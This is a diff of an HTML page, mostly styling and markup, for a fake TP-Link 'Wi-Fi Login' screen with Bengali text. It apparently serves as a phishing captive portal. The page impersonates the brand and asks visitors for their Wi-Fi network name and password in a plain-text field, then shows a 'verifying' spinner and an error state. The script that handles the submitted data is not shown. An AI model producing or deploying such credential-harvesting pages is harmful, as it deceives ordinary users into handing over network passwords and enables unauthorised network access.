@@ -1,371 +1,352 @@
-
+ 
 <!DOCTYPE html>
 <html lang="bn">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#0a4fd0">
-<title>TP-Link | Wi-Fi Login</title>
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;600;700&family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<meta name="theme-color" content="#0b52c8">
+<title>TP-Link | Log In</title>
+<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@500;600;700&family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
 <style>
   :root{
-    --blue:#0b62e0; --blue2:#1a86f5; --deep:#04214f;
-    --ink:#0a2440; --muted:#6b8299; --line:#dbe7f5;
+    --navy:#0a2a5e; --navy2:#0b3f8f; --blue:#1c7ff0; --blue2:#0a53cf;
+    --edge:#2f86e8; --ink:#0b2a52; --mut:#5c7794;
     --red:#e01b2e;
-    --font:"Inter","Hind Siliguri",system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;
+    --f:"Inter","Hind Siliguri",-apple-system,"Segoe UI",Roboto,Arial,sans-serif;
   }
   *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  html,body{margin:0}
-  body{
-    font-family:var(--font); min-height:100vh; color:#fff;
+  html,body{margin:0;padding:0}
+  body{font-family:var(--f);min-height:100vh;color:#fff;overflow-x:hidden;
+    background:#0b52c8;
+    display:flex;flex-direction:column;align-items:center;
+    padding:0 0 18px;padding-top:env(safe-area-inset-top)}
+
+  /* ================= SCENE ================= */
+  .scene{position:fixed;inset:0;z-index:0;overflow:hidden;
     background:
-      radial-gradient(150% 78% at 50% -8%, #3ab4ff 0%, #0f77f0 26%, #0a4bb8 50%, #052a68 74%, #02132f 100%);
-    display:flex; flex-direction:column; align-items:center;
-    padding:0 16px 30px; padding-top:calc(20px + env(safe-area-inset-top));
-    overflow-x:hidden;
-  }
-  /* ---------- ambience ---------- */
-  .amb{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}
-  .amb:before{content:"";position:absolute;inset:0;
-    background-image:linear-gradient(rgba(255,255,255,.05) 1px,transparent 1px),
-                     linear-gradient(90deg,rgba(255,255,255,.05) 1px,transparent 1px);
-    background-size:44px 44px;
-    mask-image:radial-gradient(120% 60% at 50% 20%,#000 20%,transparent 75%)}
-  .amb .orb{position:absolute;border-radius:50%;filter:blur(2px)}
-  .amb .o1{width:300px;height:300px;left:-110px;top:-90px;background:radial-gradient(circle at 35% 35%,#63d3ff,#0b63d6);opacity:.55}
-  .amb .o2{width:240px;height:240px;right:-100px;top:110px;background:radial-gradient(circle at 35% 35%,#37f0b0,#0a7a5a);opacity:.4}
-  .amb .o3{width:260px;height:260px;left:-90px;bottom:-90px;background:radial-gradient(circle at 35% 35%,#4fc3ff,#0a3a8a);opacity:.45}
-  .amb .halo{position:absolute;left:50%;top:150px;transform:translateX(-50%);
-    width:560px;height:560px;border-radius:50%;
-    background:radial-gradient(circle,rgba(120,215,255,.42),transparent 62%)}
+      radial-gradient(120% 55% at 50% 8%, #1f8bff 0%, #0b52c8 34%, #073a91 58%, #062a6b 78%, #04193f 100%)}
+  .scene .blur{position:absolute;inset:0;filter:blur(4px)}
+  /* sky streaks */
+  .scene .streak{position:absolute;height:2px;border-radius:2px;
+    background:linear-gradient(90deg,transparent,rgba(140,235,255,.85),transparent)}
+  .s1{top:22%;left:-10%;width:60%;transform:rotate(-7deg)}
+  .s2{top:34%;right:-14%;width:64%;transform:rotate(9deg);opacity:.75}
+  .s3{top:48%;left:24%;width:52%;transform:rotate(-3deg);opacity:.5}
+  /* buildings */
+  .bld{position:absolute;bottom:38%;border-radius:6px 6px 0 0;
+    background:linear-gradient(180deg,#0a2f66,#071f47);
+    box-shadow:inset 0 0 0 1px rgba(120,200,255,.18)}
+  .b1{left:-6%;width:30%;height:22%}
+  .b2{left:22%;width:16%;height:15%;bottom:41%}
+  .b3{right:-8%;width:34%;height:26%}
+  .b4{right:20%;width:14%;height:13%;bottom:41%}
+  .win{position:absolute;width:5px;height:6px;border-radius:1px;background:#ffd98a;opacity:.85;
+    box-shadow:0 0 6px rgba(255,205,120,.9)}
+  /* trees */
+  .tree{position:absolute;bottom:36%;border-radius:50% 50% 44% 44%;
+    background:radial-gradient(circle at 35% 30%,#2fae66,#0b5c33);filter:blur(2px);opacity:.85}
+  .t1{left:-4%;width:34%;height:20%}
+  .t2{right:-4%;width:30%;height:17%}
+  /* ground */
+  .road{position:absolute;left:0;right:0;bottom:0;height:40%;
+    background:linear-gradient(180deg,#0a4fb0,#0b6ed6 40%,#2ea8e8)}
+  .road:before{content:"";position:absolute;inset:0;
+    background:radial-gradient(60% 60% at 50% 0%,rgba(140,240,255,.55),transparent 70%)}
+  /* leaves */
+  .leaf{position:absolute;border-radius:60% 40% 55% 45%;
+    background:radial-gradient(circle at 35% 30%,#48d47f,#0b6b36);filter:blur(3px);opacity:.9}
+  .lf1{left:-14%;top:-6%;width:44%;height:20%;transform:rotate(-14deg)}
+  .lf2{left:-10%;bottom:-4%;width:34%;height:15%;transform:rotate(8deg)}
+  .lf3{right:-12%;bottom:-6%;width:36%;height:16%;transform:rotate(-8deg)}
+  .lf4{right:-14%;top:-8%;width:30%;height:13%;transform:rotate(12deg);opacity:.7}
 
-  .shell{position:relative;z-index:2;width:100%;max-width:432px}
+  .shell{position:relative;z-index:2;width:100%;max-width:440px;padding:0 16px}
 
-  /* ---------- brand ---------- */
-  .brand{display:flex;align-items:center;justify-content:center;gap:11px;margin-top:4px}
-  .mark{width:54px;height:54px;border-radius:17px;background:#fff;display:grid;place-items:center;
-    box-shadow:0 10px 26px rgba(0,20,60,.35), inset 0 -3px 0 rgba(0,60,140,.08)}
-  .mark b{font:900 27px/1 "Inter",Arial;letter-spacing:-2.5px;color:#0b62e0;transform:translateY(-1px)}
-  .word{font:800 33px/1 "Inter",Arial;letter-spacing:-1.3px}
-  .tag{text-align:center;font-size:12.5px;letter-spacing:.6px;text-transform:uppercase;
-    opacity:.72;margin-top:9px;font-weight:600}
-  .pillwrap{text-align:center;margin-top:14px}
-  .pill{display:inline-block;font-family:"Hind Siliguri",var(--font);font-size:15px;font-weight:600;
-    padding:7px 16px;border-radius:999px;background:rgba(255,255,255,.13);
-    border:1px solid rgba(255,255,255,.26);backdrop-filter:blur(6px)}
+  /* ================= BRAND ================= */
+  .brand{display:flex;align-items:center;justify-content:center;gap:12px;margin-top:22px}
+  .brand svg{width:76px;height:76px}
+  .brand b{font:800 44px/1 "Inter",Arial;letter-spacing:-2px;
+    text-shadow:0 4px 16px rgba(0,20,60,.5)}
+  .slogan{text-align:center;font-size:17.5px;font-weight:600;margin-top:6px;
+    letter-spacing:.1px;text-shadow:0 2px 12px rgba(0,15,50,.55)}
+  .bn{display:block;text-align:center;font-family:"Hind Siliguri",var(--f);
+    font-size:14px;font-weight:600;margin-top:4px;opacity:.92}
 
-  /* ---------- device art ---------- */
-  .stage{position:relative;display:flex;justify-content:center;margin:8px 0 0}
-  .stage svg{width:250px;height:auto;filter:drop-shadow(0 20px 30px rgba(0,12,40,.55))}
-  .waves{position:absolute;top:-6px;left:50%;transform:translateX(-50%);display:flex;flex-direction:column;align-items:center;gap:4px}
-  .waves i{display:block;border:2.5px solid rgba(190,245,255,.85);border-bottom-color:transparent;
-    border-left-color:transparent;border-right-color:transparent;border-radius:50%;animation:wv 2s ease-in-out infinite}
-  .waves i:nth-child(1){width:58px;height:29px;opacity:.9}
-  .waves i:nth-child(2){width:40px;height:20px;opacity:.6;animation-delay:.2s}
-  .waves i:nth-child(3){width:22px;height:11px;opacity:.4;animation-delay:.4s}
-  @keyframes wv{0%,100%{transform:translateY(0);opacity:.35}50%{transform:translateY(-3px);opacity:.95}}
+  /* ================= ROUTER ================= */
+  .hero{position:relative;display:flex;justify-content:center;margin:2px 0 0;height:250px}
+  .hero svg.dev{position:absolute;bottom:0;width:300px;height:auto;
+    filter:drop-shadow(0 24px 26px rgba(0,15,45,.6))}
+  .arcs{position:absolute;top:14px;left:50%;transform:translateX(-50%);
+    display:flex;flex-direction:column;align-items:center;gap:7px}
+  .arcs i{border:5px solid #8ff0ff;border-bottom-color:transparent;
+    border-left-color:transparent;border-right-color:transparent;border-radius:50%;
+    filter:drop-shadow(0 0 9px #4fe3ff);animation:ar 2.4s ease-in-out infinite}
+  .arcs i:nth-child(1){width:104px;height:52px}
+  .arcs i:nth-child(2){width:72px;height:36px;animation-delay:.22s}
+  .arcs i:nth-child(3){width:40px;height:20px;animation-delay:.44s}
+  @keyframes ar{0%,100%{opacity:.45;transform:translateY(0)}50%{opacity:1;transform:translateY(-4px)}}
 
-  /* ---------- card ---------- */
-  .card{position:relative;z-index:3;width:100%;margin-top:14px;background:#fff;color:var(--ink);
-    border-radius:26px;padding:22px 18px 18px;box-shadow:0 26px 55px rgba(1,14,42,.45);
-    border:1px solid rgba(255,255,255,.6)}
-  .head{display:flex;align-items:center;justify-content:center;gap:9px}
-  .head svg{width:33px;height:33px;flex:0 0 auto}
-  h1{margin:0;font-size:21.5px;font-weight:800;letter-spacing:-.4px}
-  .sub{text-align:center;font-size:12.5px;color:var(--muted);margin:9px 0 17px}
+  /* ================= CARD ================= */
+  .card{position:relative;z-index:3;background:#fff;color:var(--ink);
+    border-radius:30px;padding:24px 20px 20px;
+    box-shadow:0 26px 50px rgba(2,20,60,.45), 0 0 0 1px rgba(255,255,255,.7);
+    margin-top:-8px}
+  .head{display:flex;align-items:center;justify-content:center;gap:11px}
+  .head svg{width:38px;height:38px;flex:0 0 auto}
+  h1{margin:0;font-size:25px;font-weight:800;letter-spacing:-.7px}
+  .sub{display:flex;align-items:center;justify-content:center;gap:10px;
+    margin:12px 0 18px;color:var(--mut);font-size:14px}
+  .sub:before,.sub:after{content:"";height:1px;background:#cfdff1;flex:1;max-width:52px}
 
-  .field{position:relative;display:flex;align-items:center;gap:10px;height:56px;padding:0 13px;
-    border:1.7px solid var(--line);border-radius:15px;background:#fbfdff;margin-bottom:12px;
-    transition:border-color .16s, box-shadow .16s, background .16s}
-  .field:focus-within{border-color:var(--blue);background:#fff;box-shadow:0 0 0 4px rgba(11,98,224,.11)}
-  .field .i{width:21px;height:21px;flex:0 0 auto;color:#1568cf}
-  .field input{flex:1;min-width:0;border:0;outline:0;background:transparent;font:500 16px var(--font);color:var(--ink)}
-  .field input::placeholder{color:#93a9c0;font-weight:400}
-  .tap{width:32px;height:32px;flex:0 0 auto;border:0;border-radius:9px;background:transparent;
-    display:grid;place-items:center;color:#1568cf;cursor:pointer}
-  .tap:active{background:#e9f2ff}
-  .eye .on{display:none}.eye.rev .off{display:none}.eye.rev .on{display:block}
+  .field{position:relative;display:flex;align-items:center;gap:12px;height:58px;
+    border:2px solid var(--edge);border-radius:17px;padding:0 14px;margin-bottom:14px;
+    background:#fff;transition:box-shadow .16s,border-color .16s}
+  .field:focus-within{box-shadow:0 0 0 4px rgba(28,127,240,.14)}
+  .field .i{width:23px;height:23px;flex:0 0 auto;color:var(--navy2)}
+  .field input{flex:1;min-width:0;border:0;outline:0;background:transparent;
+    font:500 16.5px var(--f);color:var(--ink)}
+  .field input::placeholder{color:#7f97ae;font-weight:500}
+  .tap{width:34px;height:34px;flex:0 0 auto;border:0;border-radius:9px;background:transparent;
+    display:grid;place-items:center;color:var(--navy2);cursor:pointer}
+  .tap:active{background:#eaf3ff}
+  .eye .on{display:none}
+  .eye.rev .off{display:none}
+  .eye.rev .on{display:block}
 
-  .drop{position:absolute;left:0;right:0;top:60px;background:#fff;border:1.6px solid var(--line);
-    border-radius:15px;box-shadow:0 16px 30px rgba(8,36,80,.18);overflow:hidden;display:none;z-index:20}
+  .drop{position:absolute;left:0;right:0;top:62px;background:#fff;border:2px solid var(--edge);
+    border-radius:16px;box-shadow:0 16px 30px rgba(8,36,80,.2);overflow:hidden;display:none;z-index:30}
   .drop.open{display:block}
   .drop button{display:block;width:100%;border:0;background:#fff;text-align:left;
-    padding:13px 15px;font:500 15px var(--font);color:var(--ink);cursor:pointer}
+    padding:14px 16px;font:500 15.5px var(--f);color:var(--ink);cursor:pointer}
   .drop button+button{border-top:1px solid #eef4fb}
   .drop button:active{background:#eaf3ff}
 
-  .cta{width:100%;height:57px;margin-top:4px;border:0;border-radius:999px;cursor:pointer;
-    display:flex;align-items:center;justify-content:center;gap:10px;
-    font:700 17.5px var(--font);color:#fff;
-    background:linear-gradient(180deg,#2192ff,#0a53cf);
-    box-shadow:0 14px 26px rgba(11,98,224,.42), inset 0 1px 0 rgba(255,255,255,.35)}
+  .cta{width:100%;height:60px;border:0;border-radius:999px;cursor:pointer;
+    display:flex;align-items:center;justify-content:center;gap:11px;
+    font:700 19px var(--f);color:#fff;
+    background:linear-gradient(180deg,#2f9bff 0%,#0d63e2 55%,#0a4fc4 100%);
+    box-shadow:0 14px 26px rgba(10,79,196,.45), inset 0 1px 0 rgba(255,255,255,.4)}
   .cta:active{transform:translateY(1px)}
-  .cta svg{width:21px;height:21px}
+  .cta svg{width:24px;height:24px}
 
-  .strip{display:flex;margin-top:17px;padding-top:15px;border-top:1px solid #eef4fb}
-  .strip .it{flex:1;text-align:center;position:relative;padding:0 2px}
-  .strip .it+.it:before{content:"";position:absolute;left:0;top:5px;bottom:5px;width:1px;background:#e9f1fa}
-  .strip svg{width:23px;height:23px;color:#0f549c;display:block;margin:0 auto 6px}
-  .strip span{font-size:10.4px;line-height:1.25;font-weight:600;color:#35526f;display:block}
+  .strip{display:flex;margin-top:20px;padding-top:4px}
+  .strip .it{flex:1;text-align:center;position:relative;padding:0 1px}
+  .strip .it+.it:before{content:"";position:absolute;left:0;top:6px;bottom:6px;width:1px;background:#d9e8f7}
+  .strip svg{width:27px;height:27px;color:var(--navy2);display:block;margin:0 auto 7px}
+  .strip span{font-size:11.5px;line-height:1.28;font-weight:600;color:#22415f;display:block}
 
-  /* ---------- states ---------- */
-  .st{display:none;text-align:center;padding:28px 6px 20px}
+  /* ================= STATES ================= */
+  .st{display:none;text-align:center;padding:30px 6px 22px}
   .st.on{display:block}
-  .ring{width:58px;height:58px;margin:0 auto 18px;border-radius:50%;
-    border:5px solid #e2eefb;border-top-color:var(--blue);animation:spin .8s linear infinite}
-  @keyframes spin{to{transform:rotate(360deg)}}
-  .st h2{font-size:18px;margin:0 0 7px;font-weight:800}
-  .st .sm{font-size:13px;color:var(--muted);margin:0;line-height:1.6}
-  .badge{width:74px;height:74px;margin:0 auto 16px;border-radius:50%;display:grid;place-items:center;
-    background:rgba(224,27,46,.09);border:3px solid rgba(224,27,46,.32);animation:pop .34s ease-out}
-  .badge svg{width:36px;height:36px;color:var(--red)}
-  @keyframes pop{from{transform:scale(.5);opacity:0}to{transform:scale(1);opacity:1}}
-  .msg{font-family:"Hind Siliguri",var(--font);color:var(--red);font-weight:600;
-    font-size:14.5px;line-height:1.9;margin:2px 0 0}
-  .again{display:inline-block;margin-top:18px;padding:9px 22px;border-radius:999px;
-    border:1.7px solid var(--line);color:#0a53cf;font:700 13.5px var(--font);text-decoration:none}
+  .spin{width:60px;height:60px;margin:0 auto 20px;border-radius:50%;
+    border:5px solid #dceafb;border-top-color:var(--blue);animation:sp .8s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .st h2{font-size:19px;margin:0 0 8px;font-weight:800}
+  .st .sm{font-size:13.5px;color:var(--mut);margin:0;line-height:1.6}
+  .badge{width:78px;height:78px;margin:0 auto 18px;border-radius:50%;display:grid;place-items:center;
+    background:rgba(224,27,46,.09);border:3px solid rgba(224,27,46,.32);animation:pp .34s ease-out}
+  .badge svg{width:38px;height:38px;color:var(--red)}
+  @keyframes pp{from{transform:scale(.5);opacity:0}to{transform:scale(1);opacity:1}}
+  .msg{font-family:"Hind Siliguri",var(--f);color:var(--red);font-weight:600;
+    font-size:15px;line-height:1.95;margin:0}
+  .again{display:inline-block;margin-top:20px;padding:10px 24px;border-radius:999px;
+    border:2px solid #cfe1f7;color:var(--blue2);font:700 14px var(--f);text-decoration:none}
   .again:active{background:#eef5ff}
 
-  footer{position:relative;z-index:2;margin-top:22px;font-size:12.5px;letter-spacing:.5px;opacity:.75}
+  footer{position:relative;z-index:2;display:flex;align-items:center;justify-content:center;
+    gap:12px;margin-top:16px;font-size:13.5px;font-weight:600;
+    color:#e8f6ff;text-shadow:0 1px 8px rgba(0,20,50,.6)}
+  footer i{display:block;width:54px;height:1.5px;background:rgba(230,246,255,.75)}
   .hid{display:none!important}
 
-  /* ---------- debug pill ---------- */
-  #dbg{position:fixed;left:12px;bottom:12px;z-index:99;max-width:78vw;
-    font:600 11.5px/1.45 var(--font);padding:8px 12px;border-radius:12px;
-    background:rgba(3,18,45,.88);color:#cfe6ff;border:1px solid rgba(120,200,255,.35);
-    backdrop-filter:blur(6px);display:none;word-break:break-word}
+  #dbg{position:fixed;left:10px;bottom:10px;z-index:99;max-width:80vw;display:none;
+    font:600 11.5px/1.45 var(--f);padding:8px 12px;border-radius:12px;
+    background:rgba(3,18,45,.9);color:#cfe6ff;border:1px solid rgba(120,200,255,.4);
+    word-break:break-word}
   #dbg.show{display:block}
-  #dbg.ok{color:#8ef5b8;border-color:rgba(120,255,180,.4)}
-  #dbg.bad{color:#ffb3bd;border-color:rgba(255,140,155,.45)}
+  #dbg.ok{color:#8ef5b8;border-color:rgba(120,255,180,.45)}
+  #dbg.bad{color:#ffb3bd;border-color:rgba(255,140,155,.5)}
 </style>
 </head>
 <body>
 
-<div class="amb">
-  <div class="halo"></div>
-  <div class="orb o1"></div><div class="orb o2"></div><div class="orb o3"></div>
+<div class="scene">
+  <div class="blur">
+    <div class="streak s1"></div><div class="streak s2"></div><div class="streak s3"></div>
+    <div class="bld b1"><span class="win" style="left:20%;top:30%"></span><span class="win" style="left:46%;top:52%"></span><span class="win" style="left:70%;top:24%"></span><span class="win" style="left:32%;top:70%"></span></div>
+    <div class="bld b2"><span class="win" style="left:34%;top:36%"></span><span class="win" style="left:62%;top:62%"></span></div>
+    <div class="bld b3"><span class="win" style="left:18%;top:26%"></span><span class="win" style="left:44%;top:48%"></span><span class="win" style="left:72%;top:30%"></span><span class="win" style="left:56%;top:72%"></span></div>
+    <div class="bld b4"><span class="win" style="left:40%;top:40%"></span><span class="win" style="left:66%;top:66%"></span></div>
+    <div class="tree t1"></div><div class="tree t2"></div>
+    <div class="road"></div>
+  </div>
+  <div class="leaf lf1"></div><div class="leaf lf2"></div>
+  <div class="leaf lf3"></div><div class="leaf lf4"></div>
 </div>
 
 <div class="shell">
   <div class="brand">
-    <div class="mark"><b>tp</b></div>
-    <div class="word">tp-link</div>
+    <svg viewBox="0 0 100 100" aria-hidden="true">
+      <g fill="#5ce6f5">
+        <rect x="4" y="27" width="46" height="13" rx="6.5"/>
+        <circle cx="60" cy="33.5" r="19" fill="none" stroke="#5ce6f5" stroke-width="13"/>
+        <rect x="53.5" y="33.5" width="13" height="42" rx="6.5"/>
+      </g>
+    </svg>
+    <b>tp-link</b>
   </div>
-  <div class="tag">Smarter · Stronger · Together</div>
-  <div class="pillwrap"><div class="pill">আপনার ওয়াইফাই নেটওয়ার্কে লগইন করুন</div></div>
+  <div class="slogan">Smarter. Stronger. Together.</div>
+  <span class="bn">আপনার ওয়াইফাই নেটওয়ার্কে লগইন করুন</span>
 
-  <div class="stage">
-    <div class="waves"><i></i><i></i><i></i></div>
-    <svg viewBox="0 0 260 168" aria-hidden="true">
+  <div class="hero">
+    <div class="arcs"><i></i><i></i><i></i></div>
+    <svg class="dev" viewBox="0 0 300 215" aria-hidden="true">
       <defs>
-        <linearGradient id="body" x1="0" y1="0" x2="0" y2="1">
-          <stop offset="0" stop-color="#ffffff"/><stop offset=".45" stop-color="#e8f1fb"/>
-          <stop offset="1" stop-color="#b9cee6"/>
+        <linearGradient id="bd" x1="0" y1="0" x2="0" y2="1">
+          <stop offset="0" stop-color="#ffffff"/><stop offset=".5" stop-color="#eef5fd"/>
+          <stop offset=".78" stop-color="#c8d9ec"/><stop offset="1" stop-color="#9db4cd"/>
         </linearGradient>
-        <linearGradient id="edge" x1="0" y1="0" x2="1" y2="1">
-          <stop offset="0" stop-color="#8fe9ff"/><stop offset="1" stop-color="#1f8ef7"/>
+        <linearGradient id="an" x1="0" y1="0" x2="1" y2="0">
+          <stop offset="0" stop-color="#ffffff"/><stop offset=".55" stop-color="#e3edf8"/>
+          <stop offset="1" stop-color="#a8bed6"/>
         </linearGradient>
-        <linearGradient id="ant" x1="0" y1="0" x2="1" y2="0">
-          <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#b3c9e2"/>
-        </linearGradient>
+        <radialGradient id="gl" cx=".5" cy=".5">
+          <stop offset="0" stop-color="#7fe9ff" stop-opacity=".95"/>
+          <stop offset="1" stop-color="#3fd0ff" stop-opacity="0"/>
+        </radialGradient>
+        <filter id="fz" x="-60%" y="-60%" width="220%" height="220%">
+          <feGaussianBlur stdDeviation="5"/>
+        </filter>
       </defs>
-      <g>
-        <rect x="62" y="6" width="11" height="74" rx="5.5" fill="url(#ant)" transform="rotate(-11 67 43)"/>
-        <rect x="187" y="6" width="11" height="74" rx="5.5" fill="url(#ant)" transform="rotate(11 192 43)"/>
-      </g>
-      <ellipse cx="130" cy="150" rx="84" ry="11" fill="#031634" opacity=".45"/>
-      <path d="M42 92c0-13 9-19 20-20h136c11 1 20 7 20 20v22c0 13-9 19-20 19H62c-11 0-20-6-20-19z" fill="url(#body)"/>
-      <path d="M42 92c0-13 9-19 20-20h136c11 1 20 7 20 20v4H42z" fill="#fff" opacity=".75"/>
-      <rect x="58" y="112" width="144" height="6" rx="3" fill="#0a3a72" opacity=".14"/>
-      <g fill="url(#edge)">
-        <circle cx="76" cy="130" r="3.6"/><circle cx="92" cy="130" r="3.6"/>
-        <circle cx="108" cy="130" r="3.6"/><circle cx="124" cy="130" r="3.6" opacity=".45"/>
-      </g>
-      <text x="130" y="106" text-anchor="middle" font-family="Inter,Arial" font-size="15"
-            font-weight="800" fill="#11508f" letter-spacing="-.4">tp-link</text>
-      <rect x="96" y="140" width="68" height="5" rx="2.5" fill="#0a3a72" opacity=".22"/>
+
+      <ellipse cx="150" cy="196" rx="118" ry="16" fill="url(#gl)"/>
+      <ellipse cx="150" cy="188" rx="122" ry="15" fill="none" stroke="#5ce6f5" stroke-width="2" opacity=".55"/>
+      <ellipse cx="150" cy="184" rx="150" ry="22" fill="#02132f" opacity=".22" filter="url(#fz)"/>
+
+      <path d="M92 104 L66 26" stroke="url(#an)" stroke-width="14" stroke-linecap="round"/>
+      <path d="M208 104 L234 26" stroke="url(#an)" stroke-width="14" stroke-linecap="round"/>
+      <path d="M66 26 l-3-11" stroke="#8fa7bf" stroke-width="12" stroke-linecap="round"/>
+      <path d="M234 26 l3-11" stroke="#8fa7bf" stroke-width="12" stroke-linecap="round"/>
+
+      <path d="M52 138c0-22 16-30 34-31h128c18 1 34 9 34 31v12c0 20-16 27-34 27H86c-18 0-34-7-34-27z" fill="url(#bd)"/>
+      <path d="M52 138c0-22 16-30 34-31h128c18 1 34 9 34 31v5H52z" fill="#fff" opacity=".85"/>
+      <path d="M64 168h172" stroke="#93aac4" stroke-width="1.4" opacity=".55"/>
+      <rect x="112" y="152" width="76" height="10" rx="5" fill="#4fe3ff" filter="url(#fz)" opacity=".9"/>
+      <rect x="112" y="152" width="76" height="8" rx="4" fill="#b6f4ff"/>
+      <text x="150" y="131" text-anchor="middle" font-family="Inter,Arial" font-size="16"
+            font-weight="800" fill="#2c4f74" letter-spacing="-.5">tp-link</text>
     </svg>
   </div>
+
+  <main class="card">
+    <div id="login">
+      <div class="head">
+        <svg viewBox="0 0 24 24">
+          <path d="M12 1.8l7.6 3.2v6.4c0 5.4-3.3 9.1-7.6 10.8C7.7 20.5 4.4 16.8 4.4 11.4V5z" fill="#0b52c8"/>
+          <rect x="8.7" y="10.4" width="6.6" height="5.4" rx="1.2" fill="#fff"/>
+          <path d="M10.1 10.4V9a1.9 1.9 0 0 1 3.8 0v1.4" fill="none" stroke="#fff" stroke-width="1.6" stroke-linecap="round"/>
+        </svg>
+        <h1>Welcome to TP-Link</h1>
+      </div>
+      <div class="sub">Log in to manage your Wi-Fi network</div>
+
+      <form id="f" autocomplete="off" novalidate onsubmit="return doLogin(event)">
+        <div class="field">
+          <svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+            <path d="M2 8.4a15.8 15.8 0 0 1 20 0"/><path d="M5.4 12.3a10.8 10.8 0 0 1 13.2 0"/>
+            <path d="M8.9 16.2a5.4 5.4 0 0 1 6.2 0"/><circle cx="12" cy="20" r="1.6" fill="currentColor" stroke="none"/>
+          </svg>
+          <input id="ssid" type="text" placeholder="Wi-Fi Name (SSID)" spellcheck="false">
+          <button class="tap" type="button" id="chev" aria-label="Networks">
+            <svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="M5.5 9l6.5 6.5L18.5 9"/></svg>
+          </button>
+          <div class="drop" id="drop"></div>
+        </div>
+
+        <div class="field">
+          <svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="4" y="10.3" width="16" height="9.7" rx="2.8"/><path d="M8 10.3V7.7a4 4 0 0 1 8 0v2.6"/>
+          </svg>
+          <input id="pwd" type="text" placeholder="Wi-Fi Password" spellcheck="false">
+          <button class="tap eye" type="button" id="eye" aria-label="Toggle password">
+            <svg class="off" viewBox="0 0 24 24" width="23" height="23" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M3 3l18 18"/><path d="M10.6 6.3A9.6 9.6 0 0 1 12 6.2c5 0 8.3 4 9 5.8-.4.8-1.3 2.3-2.9 3.6"/>
+              <path d="M6.4 8.1C4.8 9.4 3.7 11 3 11.9c.7 1.8 4 5.9 9 5.9 1.3 0 2.5-.3 3.6-.8"/>
+              <path d="M9.9 10.2a3 3 0 0 0 4.1 4.2"/>
+            </svg>
+            <svg class="on" viewBox="0 0 24 24" width="23" height="23" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M3 11.9c.7-1.8 4-5.9 9-5.9s8.3 4.1 9 5.9c-.7 1.8-4 5.9-9 5.9s-8.3-4.1-9-5.9z"/><circle cx="12" cy="11.9" r="3"/>
+            </svg>
+          </button>
+        </div>
+
+        <button class="cta" type="submit" id="go">
+          <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M10 17l5-5-5-5"/><path d="M15 12H3"/><path d="M14 3.4h4.4A2.6 2.6 0 0 1 21 6v12a2.6 2.6 0 0 1-2.6 2.6H14"/>
+          </svg>
+          Log In
+        </button>
+      </form>
+
+      <div class="strip">
+        <div class="it">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round"><path d="M3.5 18.5a8.5 8.5 0 1 1 17 0"/><path d="M12 14.5l4.2-4.2"/><circle cx="12" cy="18.5" r="1.7" fill="currentColor" stroke="none"/></svg>
+          <span>High Speed<br>Wi-Fi</span>
+        </div>
+        <div class="it">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7.2 3.1v6c0 4.7-3.1 7.9-7.2 9.5C7.9 19.1 4.8 15.9 4.8 11.2V6.1z"/><path d="M9 12l2.1 2.1L15.2 10"/></svg>
+          <span>Advanced<br>Security</span>
+        </div>
+        <div class="it">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3.3"/><path d="M19.3 14.9a1.6 1.6 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.6 1.6 0 0 0-1.8-.3 1.6 1.6 0 0 0-1 1.5v.2a2 2 0 1 1-4 0v-.1a1.6 1.6 0 0 0-1-1.5 1.6 1.6 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.6 1.6 0 0 0 .3-1.8 1.6 1.6 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.2a1.6 1.6 0 0 0 1.4-1 1.6 1.6 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.6 1.6 0 0 0 1.8.3h.1a1.6 1.6 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.2a1.6 1.6 0 0 0 1 1.4 1.6 1.6 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.6 1.6 0 0 0-.3 1.8v.1a1.6 1.6 0 0 0 1.5 1h.2a2 2 0 1 1 0 4h-.2a1.6 1.6 0 0 0-1.4 1z"/></svg>
+          <span>Easy Setup</span>
+        </div>
+        <div class="it">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.6L12 3l9 7.6"/><path d="M5.6 9.6V20h12.8V9.6"/><path d="M10 20v-4.9h4V20"/></svg>
+          <span>Smart Home</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="st" id="verify">
+      <div class="spin"></div>
+      <h2>যাচাই করা হচ্ছে…</h2>
